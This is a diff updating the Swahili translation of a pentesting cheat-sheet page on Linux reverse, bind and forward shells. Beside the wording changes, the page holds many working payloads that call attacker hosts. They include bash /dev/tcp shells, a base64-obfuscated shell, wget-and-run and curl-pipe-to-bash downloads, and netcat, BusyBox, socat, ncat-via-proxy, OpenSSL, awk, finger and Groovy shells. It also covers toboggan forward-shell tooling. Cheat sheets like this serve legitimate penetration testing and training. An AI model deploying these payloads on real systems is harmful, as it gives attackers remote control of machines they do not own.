@@ -1,14 +1,14 @@
-# Shells - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>Shelli - Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Ikiwa una maswali kuhusu shell hizi, unaweza kuzikagua kupitia** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
+**Ikiwa una maswali kuhusu shelli hizi, unaweza kuziangalia kwa kutumia** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>TTY Kamili
 
-**Baada ya kupata reverse shell**[ **soma ukurasa huu ili upate Full TTY**](full-ttys.md)**.**
+**Baada ya kupata shelli ya kurudi nyuma**[ **soma ukurasa huu ili kupata TTY kamili**](full-ttys.md).
 
-Payload za msingi za reverse shell zilizokusanywa hapa chini pia zimeandikwa katika cheat sheets za HighOn.Coffee na PayloadsAllTheThings; thibitisha upatikanaji wa interpreter na utility kwenye target kabla ya kuchagua mojawapo.<sup>[[1]](#references)[[4]](#references)</sup>
+Mizigo msingi ya shelli za kurudi nyuma iliyokusanywa hapa chini pia imeandikwa katika karatasi za kudokeza za HighOn.Coffee na PayloadsAllTheThings; hakikisha kuwa mkalimani na huduma zinapatikana kwenye lengwa kabla ya kuchagua mojawapo.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -25,9 +25,9 @@ exec 5<>/dev/tcp/<ATTACKER-IP>/<PORT>; while read line 0<&5; do $line 2>&5 >&5; 
 exec >&0
 ```
 
-Usisahau kujaribu pia shells nyingine: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh, na bash.
+Usisahau kujaribu na shelli nyingine: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh na bash.
 
-### Shell salama kwa alama
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>Shelli salama kwa alama
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Maelezo ya shell
+#### <span class="translation-source-anchor" id="shell-explanation"></span>Maelezo ya shelli
 
-Mambo yafuatayo yanafupisha tabia ya Bash iliyorekodiwa kuhusu mwingiliano na uelekezaji upya:<sup>[[10]](#references)[[11]](#references)</sup>
+Mambo yafuatayo yanafupisha tabia ya Bash iliyoandikwa kuhusu mwingiliano na uelekezaji upya:<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: Sehemu hii ya amri huanzisha shell ya Bash ya mwingiliano (`-i`).
-2. **`>&`**: Sehemu hii ya amri ni kifupisho cha **kuelekeza upya matokeo ya kawaida** (`stdout`) na **makosa ya kawaida** (`stderr`) kwenye **lengwa lilelile**.
-3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Hii ni faili maalum **inayowakilisha muunganisho wa TCP kwenye anwani ya IP na porti iliyobainishwa**.
-   - Kwa **kuelekeza upya mitiririko ya matokeo na makosa kwenye faili hii**, amri hutuma matokeo ya kipindi cha shell ya mwingiliano kwenye mashine ya mshambuliaji.
-4. **`0>&1`**: Sehemu hii ya amri **huelekeza upya ingizo la kawaida (`stdin`) kwenye lengwa lilelile la matokeo ya kawaida (`stdout`)**.
+1. **`bash -i`**: Sehemu hii ya amri huanzisha shelli ya Bash ya mwingiliano (`-i`).
+2. **`>&`**: Sehemu hii ya amri ni nukuu fupi ya **kuelekeza upya matokeo ya kawaida** (`stdout`) na **makosa ya kawaida** (`stderr`) kwenye **lengwa lilelile**.
+3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Hii ni faili maalum ambayo **huashiria muunganisho wa TCP kwenye anwani ya IP na lango lililobainishwa**.
+   - Kwa **kuelekeza upya mitiririko ya matokeo na makosa kwenye faili hii**, amri hutuma matokeo ya kipindi cha shelli ya mwingiliano kwenye mashine ya mshambuliaji.
+4. **`0>&1`**: Sehemu hii ya amri **huelekeza ingizo la kawaida (`stdin`) kwenye lengwa lilelile la matokeo ya kawaida (`stdout`)**.
 
-### Unda kwenye faili na utekeleze
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>Unda kwenye faili na utekeleze
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>Shelli ya Mbele
 
-Wakati RCE inapatikana lakini reverse shell imezuiwa na firewall, NAT, au uchujaji wa trafiki inayotoka, forward shell kupitia channel ya RCE inaweza kutoa session ya nusu-interactive.<sup>[[12]](#references)</sup>
+Wakati RCE inapatikana lakini shelli ya kurudi nyuma imezuiwa na ngome, NAT au uchujaji wa trafiki inayotoka, shelli ya mbele kupitia chaneli ya RCE inaweza kutoa kipindi cha mwingiliano wa kiasi.<sup>[[12]](#references)</sup>
 
-Tool inayopendekezwa kwa kusudi hili ni [toboggan](https://github.com/n3rada/toboggan.git), ambayo hufunga primitive ya command execution ndani ya session ya interactive.<sup>[[12]](#references)</sup>
+Zana inayopendekezwa kwa madhumuni haya ni [toboggan](https://github.com/n3rada/toboggan.git), ambayo huweka kifaa cha kutekeleza amri ndani ya kipindi cha mwingiliano.<sup>[[12]](#references)</sup>
 
-Ili kutumia toboggan, tengeneza module ya Python inayolingana na muktadha wa RCE wa mfumo lengwa; interface ya module yake inatarajia function ya `execute(command, timeout)` inayorejesha matokeo ya command.<sup>[[12]](#references)</sup> Kwa mfano, module inayoitwa `nix.py` inaweza kupangwa hivi:
+Ili kutumia toboggan, unda moduli ya Python iliyolengwa kwa muktadha wa RCE wa mfumo lengwa; kiolesura cha moduli kinatarajia kitendakazi cha `execute(command, timeout)` kinachorejesha matokeo ya amri.<sup>[[12]](#references)</sup> Kwa mfano, moduli inayoitwa `nix.py` inaweza kupangwa kama ifuatavyo:
 
 ```python3
 import jwt
@@ -93,17 +93,17 @@ Endesha moduli kwa kutumia muundo wa sasa wa mstari wa amri wa toboggan:<sup>[[1
 toboggan nix.py
 ```
 
-Hii huanzisha kipindi shirikishi. Kwa backend iliyojengewa ndani ya Burp Suite, tumia `toboggan --request burp_request.xml`; kwa backend ya command-wrapper, tumia `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
+Hii huanzisha kipindi cha mwingiliano. Kwa backend iliyojengewa ndani ya Burp Suite, tumia `toboggan --request burp_request.xml`; kwa backend ya kifungashio cha amri, tumia `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
 
-Uwezekano mwingine ni utekelezaji wa forward-shell wa `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+Uwezekano mwingine ni utekelezaji wa shelli ya mbele wa `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
 
 Unahitaji kurekebisha sehemu zifuatazo:<sup>[[13]](#references)</sup>
 
-- URL ya hosti iliyo hatarini
+- URL ya seva pangishi iliyo hatarini
 - Kiambishi awali na kiambishi tamati cha payload yako (ikiwa vipo)
-- Jinsi payload inavyotumwa (headers? data? maelezo ya ziada?)
+- Jinsi payload inavyotumwa (vichwa? data? maelezo ya ziada?)
 
-Kisha, unaweza **kutuma amri** au kutumia **amri ya `upgrade`** kupata PTY kamili; utekelezaji huu hukagua matokeo kwa vipindi vya takriban sekunde 1.3.<sup>[[13]](#references)</sup>
+Kisha, unaweza **kutuma amri** au kutumia **amri ya `upgrade`** ili kupata PTY kamili; utekelezaji hukagua matokeo kwa vipindi vya takriban sekunde 1.3.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox huunganisha huduma nyingi katika programu moja ndogo inayoweza kutekelezwa na hutumika sana kwenye mifumo midogo ya Linux au iliyopachikwa. Ikiwa hakuna `nc` ya kujitegemea, angalia kama BusyBox inaitoa:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox hujumuisha huduma nyingi katika faili moja ndogo inayoweza kutekelezwa na hutumika sana kwenye mifumo midogo ya Linux au iliyopachikwa. Ikiwa hakuna `nc` inayojitegemea, angalia kama BusyBox inatoa huduma hiyo:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-Ikiwa `busybox nc` ipo lakini utekelezaji shirikishi haufanyi kazi kwa uhakika, rekebisha muundo wa FIFO kutoka sehemu ya `nc` uutumie kwenye applet hiyo:<sup>[[2]](#references)[[8]](#references)</sup>
+Ikiwa `busybox nc` ipo lakini utekelezaji wa mwingiliano hauaminiki, rekebisha muundo wa FIFO kutoka sehemu ya `nc` ili utumie applet hiyo:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -133,7 +133,7 @@ rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <
 
 ## gsocket
 
-Angalia maelekezo rasmi ya deployment katika [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/).<sup>[[14]](#references)</sup>
+Angalia maagizo rasmi ya uwekaji kwenye [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/).<sup>[[14]](#references)</sup>
 
 ```bash
 bash -c "$(curl -fsSL gsocket.io/x)"
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### Kupitia proxy ya nje iliyoainishwa
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>Kupitia proksi ya nje iliyowekwa wazi
 
-Ikiwa target inaweza kufikia proxy ya HTTP `CONNECT` au SOCKS lakini haiwezi kufungua muunganisho wa TCP wa moja kwa moja kwa listener, tumia **Ncat** katika hali ya kuunganisha. Proxy lazima iruhusu tunnel kuelekea host na port ya listener; `CONNECT` husambaza bytes tu baada ya usanidi, kwa hivyo shell ya kawaida si traffic ya HTTP wala haisimbwi kwa sababu tu inatumia proxy ya HTTP.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+Ikiwa lengo linaweza kufikia proksi ya HTTP `CONNECT` au SOCKS lakini haliwezi kuanzisha muunganisho wa TCP wa moja kwa moja kwa msikilizaji, tumia **Ncat** katika hali ya kuunganisha. Proksi lazima iruhusu handaki hadi kwenye seva pangishi na mlango wa msikilizaji; `CONNECT` husambaza baiti tu baada ya usanidi, kwa hivyo ganda la kawaida **sio** trafiki ya HTTP wala halijasimbwa kwa njia fiche kwa sababu tu linatumia proksi ya HTTP.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,7 +232,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-Kwa proxy inayohitaji uthibitishaji, Ncat hukubali `--proxy-auth` au `NCAT_PROXY_AUTH` (ya pili huepusha kuweka credentials kwenye argument za amri).<sup>[[23]](#references)</sup> Kwa chaguomsingi, proxy hutatua majina ya host lengwa; tumia `--proxy-dns local` tu pale ambapo utatuzi wa majina ya host wa ndani unahitajika.<sup>[[23]](#references)</sup> Ikiwa proxy inahitaji TLS au itifaki za programu zinazozidi `CONNECT`, tumia usafirishaji uliosimbwa kwa njia fiche unaofaa badala ya kudhani kuwa port 443 huficha raw shell; angalia [tunneling and port forwarding](../tunneling-and-port-forwarding.md) kwa usafirishaji unaotumia WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
+Kwa proksi inayohitaji uthibitishaji, Ncat hukubali `--proxy-auth` au `NCAT_PROXY_AUTH` (ya pili huepusha kuweka vitambulisho vya kuingia kwenye hoja za amri).<sup>[[23]](#references)</sup> Majina ya seva pangishi lengwa hutatuliwa na proksi kwa chaguomsingi; tumia `--proxy-dns local` tu pale ambapo utatuzi wa majina ya ndani unahitajika.<sup>[[23]](#references)</sup> Ikiwa proksi inatekeleza TLS au itifaki za programu zilizo zaidi ya `CONNECT`, tumia usafirishaji fiche unaofaa badala ya kudhani kuwa mlango wa 443 huficha ganda ghafi; tazama [uundaji wa handaki na usambazaji wa milango](../tunneling-and-port-forwarding.md) kwa usafirishaji unaotumia WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
 
 ## Golang
 
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (TCP iliyojengewa ndani)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (TCP iliyojengewa ndani)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-Vipengele vilivyoandikwa kwenye mradi ni pamoja na:<sup>[[5]](#references)</sup>
-- Historia ya amri na ukamilishaji wa tab katika interactive mode
-- `-s` kuchagua shell executable inayotumiwa na `connect`
+Vipengele vilivyoandikwa kwenye nyaraka za mradi ni pamoja na:<sup>[[5]](#references)</sup>
+- Historia ya amri na ukamilishaji wa vichupo katika hali shirikishi
+- `-s` ili kuchagua kitekelezo cha ganda kinachotumiwa na `connect`
 
 ## pwncat-cs
 
-Ikiwa tayari una **raw reverse shell** yoyote lakini unataka listener inayoweza kusanidi session inayotumika kwa urahisi zaidi, `pwncat-cs` inaweza kushughulikia muunganisho na kujaribu PTY ya mbali.<sup>[[7]](#references)</sup>
+Ikiwa tayari una **ganda lolote ghafi la kurudi nyuma** lakini unataka kisikilizaji kinachoweza kuanzisha kipindi kinachotumika kwa urahisi zaidi, `pwncat-cs` inaweza kushughulikia muunganisho na kujaribu kuanzisha PTY ya mbali.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-Pia inasaidia channel za `ssl-bind` na `ssl-connect` **zilizosimbwa**, hivyo unaweza kuitumia pamoja na payload za `ncat --ssl` au `socat OPENSSL:` unapohitaji usimbaji fiche wa usafirishaji.<sup>[[7]](#references)</sup>
+Pia inasaidia njia **zilizosimbwa kwa njia fiche** za `ssl-bind` na `ssl-connect`, kwa hivyo unaweza kuioanisha na mizigo ya `ncat --ssl` au `socat OPENSSL:` unapohitaji usimbaji fiche wa usafirishaji.<sup>[[7]](#references)</sup>
 
-## revsh (imesimbwa na iko tayari kwa pivot)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (imesimbwa kwa njia fiche na tayari kwa uelekezaji kupitia mifumo mingine)
 
-`revsh` ni client/server ndogo ya C inayotoa TTY kamili kupitia **handaki la Diffie-Hellman lililosimbwa** na inaweza kuunganisha kiolesura cha **TUN/TAP** kwa hiari ili kuwezesha pivoting ya reverse inayofanana na VPN.<sup>[[6]](#references)</sup>
+`revsh` ni kiteja/seva ndogo ya C inayotoa TTY kamili kupitia **handaki fiche la Diffie-Hellman** na inaweza kuunganisha kiolesura cha **TUN/TAP** kwa hiari ili kuwezesha uelekezaji wa aina ya VPN ya kurudi nyuma.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,16 +349,16 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-Bendera muhimu zilizoandikwa kwenye `revsh` ni pamoja na:<sup>[[6]](#references)</sup>
-- `-b`: hali ya bind-shell (iwashwe pande zote mbili)
-- `-D [LHOST:]LPORT` au `-B [RHOST:]RPORT`: uelekezaji wa SOCKS 4/4a/5 unaobadilika
-- `-x`: zima usanidi wa kiotomatiki wa proxies, ikiwemo usanidi chaguomsingi wa TUN/TAP
+Chaguo muhimu za `revsh` zilizoandikwa kwenye nyaraka ni pamoja na:<sup>[[6]](#references)</sup>
+- `-b`: hali ya ganda la kusikiliza (iwashe kwenye ncha zote mbili)
+- `-D [LHOST:]LPORT` au `-B [RHOST:]RPORT`: usambazaji wa SOCKS 4/4a/5 unaobadilika
+- `-x`: zima usanidi wa kiotomatiki wa proksi, pamoja na usanidi chaguomsingi wa TUN/TAP
 
-Tunnel iliyosimbwa kwa njia fiche huepusha kufichua trafiki ya shell kama maandishi wazi, lakini yenyewe haikiuki sera za mtandao.<sup>[[6]](#references)</sup>
+Handaki fiche huepusha kufichua trafiki ya ganda kama maandishi yasiyosimbwa, lakini lenyewe haliwezi kukwepa sera za mtandao.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-Sehemu hii hutumia amri za OpenSSL za `req`, `s_server`, na `s_client` kuunda cheti na kupitisha shell kupitia TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Sehemu hii hutumia amri za OpenSSL `req`, `s_server`, na `s_client` kuunda cheti na kuendesha shell kupitia TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
 Mshambuliaji (Kali)
 
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-Bado unaweza kutumia muundo wa kawaida wa **two-listener** unapotaka njia tofauti za ingizo/tokeo.<sup>[[16]](#references)[[17]](#references)</sup>
+Bado unaweza kutumia muundo wa kawaida wa **wasikilizaji wawili** unapotaka kutenganisha njia za ingizo/tokeo.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Shell ya kusikiliza
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Shell ya kurejesha muunganisho
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -419,9 +419,9 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-Ili kutuma command, iandike, bonyeza Enter kisha bonyeza CTRL+D (kusitisha STDIN).<sup>[[3]](#references)</sup>
+Ili kutuma amri, iandike, bonyeza Enter kisha CTRL+D (kusimamisha STDIN).<sup>[[3]](#references)</sup>
 
-**Victim**
+**Mwathiriwa**
 
 ```bash
 export X=Connected; while true; do X=`eval $(finger "$X"@<IP> 2> /dev/null')`; sleep 1; done
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-Hii itajaribu kuunganisha kwenye mfumo wako kupitia port 6001.<sup>[[2]](#references)</sup>
+Hii itajaribu kuunganisha kwenye mfumo wako kupitia mlango wa 6001.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-Ili kunasa reverse shell, tumia seva ya X inayosikiliza kwenye port 6001 kama inavyoonyeshwa hapa chini.<sup>[[2]](#references)</sup>
+Ili kupokea shell ya reverse, tumia seva ya X inayosikiliza kwenye mlango wa 6001 kama ilivyoonyeshwa hapa chini.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-na [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). DOKEZO: Java reverse shell pia hufanya kazi kwa Groovy.<sup>[[18]](#references)</sup>
+na [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). KUMBUKA: Shell ya reverse ya Java pia hufanya kazi kwa Groovy.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,29 +484,29 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Mwongozo wa haraka wa Reverse Shell: PHP, ASP, Netcat, Bash & Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Mwongozo wa haraka wa Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [1] [Karatasi ya muhtasari wa Reverse Shell: PHP, ASP, Netcat, Bash na Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Karatasi ya muhtasari wa Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
 - [3] [Kutumia Whois na Finger kwa Reverse Shells](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Mwongozo wa haraka wa Reverse Shell](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - Kisikilizaji cha port cha kisasa na reverse shell](https://github.com/robiot/rustcat)
-- [6] [revsh - Reverse shell yenye usaidizi wa terminal, tunneling ya data, na uwezo wa hali ya juu wa pivoting](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - Platform ya post-exploitation](https://github.com/calebstewart/pwncat)
+- [4] [PayloadsAllTheThings - Karatasi ya muhtasari wa Reverse Shell](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - Kisikilizaji cha kisasa cha milango na reverse shell](https://github.com/robiot/rustcat)
+- [6] [revsh - Reverse shell yenye usaidizi wa terminal, upitishaji data kwa handaki, na uwezo wa hali ya juu wa pivoting](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - jukwaa la baada ya unyonyaji](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
-- [10] [Mwongozo wa Marejeo wa Bash: Uelekezaji Upya](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
-- [11] [Mwongozo wa Marejeo wa Bash: Kuanzisha Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
+- [10] [Kitabu cha Marejeleo cha Bash: Uelekezaji Upya](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
+- [11] [Kitabu cha Marejeleo cha Bash: Kuendesha Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
 - [12] [toboggan](https://github.com/n3rada/toboggan)
 - [13] [forward-shell](https://github.com/IppSec/forward-shell)
-- [14] [Maelekezo ya deployment ya Global Socket](https://www.gsocket.io/deploy/)
+- [14] [Maelekezo ya kusambaza Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [Reverse Shell ya Groovy/Java pekee](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [Reverse Shell safi ya Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Ncat Proxying](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [20] [Uelekezaji wa Ncat kupitia seva mbadala](https://nmap.org/ncat/guide/ncat-proxy.html)
 - [21] [Utekelezaji wa Amri wa Ncat](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
-- [23] [Mwongozo wa Marejeo wa Ncat](https://nmap.org/book/ncat-man.html)
+- [23] [Mwongozo wa Marejeleo wa Ncat](https://nmap.org/book/ncat-man.html)
 - [24] [README ya wstunnel](https://github.com/erebe/wstunnel/blob/main/README.md)
 
 {{#include ../../banners/hacktricks-training.md}}
